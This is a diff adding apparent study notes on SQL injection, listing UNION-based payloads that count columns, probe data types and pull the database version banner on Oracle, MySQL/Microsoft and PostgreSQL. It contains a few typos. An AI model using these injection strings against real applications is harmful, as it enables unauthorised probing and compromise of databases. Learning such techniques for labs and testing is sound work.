@@ -1,0 +1,45 @@
+Examining the database(ORACLE, MYSQL/MICROSOFT):
+This includes:-
+1) Types and version of the database
+2) Tables and columns in the database
+
+Database Type         Query
+1)Microsoft,MySql     select @@version
+2)Oracle              select * FROM v$version
+3)PostgreSQL          select version()
+
+(Pnemonic - M,N,O,P)
+
+For example, you could use a UNION attack with the following input:
+' UNION SELECT @@version
+
+<--ORACLE-->
+
+HOW TO DETECT:
+(1) determine the number of columns-
+QUERY-> ' ORDER BY 1 -- (this query will determine the number of columns present in the table)
+
+(2) determine the datatype:
+QUERY-> ' UNION SELECT 'a', NULL --
+
+if the database is oracle then the table will use the following query:
+select username, password form table_name (table name is must)
+
+so, the query becomes:
+QUERY-> ' UNION select 'a', 'a' from DUAL --
+(here dual is the table in the oracle database which is accessable to all the users)
+
+
+(3) TO RETRIEVE THE DATABASE TYPE AND VERION:
+QUERY-> ' UNION SELECT banner, NULL FROM v$version
+
+
+
+
+<--MYSQL/MICROSOFT-->
+
+tip->while commenting if '--' doesn't work then use "#"
+
+the above two steps are same 
+in the third step:
+QUERY-> ' UNION SELECT @@version, NULL # (because there are 2 columns)
